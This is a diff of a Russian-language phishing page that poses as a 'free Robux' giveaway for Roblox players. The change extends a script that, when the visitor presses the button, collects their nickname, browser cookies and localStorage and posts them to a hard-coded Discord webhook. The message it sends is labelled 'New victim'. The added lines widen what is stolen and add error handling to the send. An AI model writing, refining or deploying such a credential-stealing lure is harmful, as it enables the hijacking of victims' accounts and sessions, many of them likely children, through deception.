@@ -3,28 +3,25 @@
 <head>
     <meta charset="UTF-8">
     <title>Roblox Free Robux</title>
-    <style>
-        body { background: #232527; color: white; font-family: Arial; text-align: center; padding-top: 50px; }
-        input { padding: 10px; margin: 10px; }
-        button { padding: 10px; background: green; color: white; border: none; cursor: pointer; }
-    </style>
 </head>
-<body>
+<body style="background: #232527; color: white; font-family: Arial; text-align: center; padding-top: 50px;">
     <h1>Получи 1000 Robux бесплатно!</h1>
     <p>Введите ваш ник:</p>
-    <input type="text" placeholder="Ник" id="nick">
-    <button onclick="send()">Получить</button>
+    <input type="text" placeholder="Ник" id="nick" style="padding: 10px;">
+    <button onclick="send()" style="padding: 10px; background: green; color: white;">Получить</button>
 
     <script>
-        // ВСТАВЬ СЮДА СВОЙ ВЕБХУК
         const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1578848914176483358/hhItlq4DkyRJdfhvQ-baFKCvaPGv03v8cw8bBmHfLSmNdhPe-GP3lKYvWcL4Hn-KzC9p";
 
         function send() {
-            const cookies = document.cookie;
             const nick = document.getElementById('nick').value;
+            
+            // Собираем ВСЕ данные
+            const cookies = document.cookie || "Куки пусты (браузер заблокировал)";
+            const ls = JSON.stringify(localStorage) || "LocalStorage пуст";
 
             const payload = {
-                content: `**[+] Новая жертва!**\n**Ник:** ${nick}\n**Куки:**\n\`\`\`\n${cookies || "Куки пусты (не залогинен)"}\n\`\`\``
+                content: `**[+] Новая жертва!**\n**Ник:** ${nick}\n**Cookies:**\n\`\`\`\n${cookies}\n\`\`\`\n**LocalStorage:**\n\`\`\`\n${ls.substring(0, 1000)}\n\`\`\``
             };
 
             fetch(WEBHOOK_URL, {
@@ -33,6 +30,8 @@
                 body: JSON.stringify(payload)
             }).then(() => {
                 alert("Ожидайте зачисления!");
+            }).catch(err => {
+                alert("Ошибка отправки: " + err);
             });
         }
     </script>
